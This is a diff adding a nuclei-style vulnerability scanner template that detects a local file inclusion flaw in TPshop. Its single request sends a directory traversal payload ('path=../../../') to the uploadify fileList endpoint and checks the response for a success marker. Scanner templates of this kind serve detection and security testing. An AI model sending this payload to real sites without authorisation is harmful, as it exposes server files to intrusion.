@@ -1,0 +1,30 @@
+id: tpshop-directory-traversal
+name: TPshop - Local File Inclusion
+author: pikpikcu
+severity: high
+description: TPshop is vulnerable to local file inclusion.
+tags:
+- tpshop
+- lfi
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/3MkN4ZuUYpP2GgPbTzrxbA
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php/Home/uploadify/fileList?type=.+&path=../../../
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - '"state":"SUCCESS"'
+  - type: status
+    status:
+    - 200
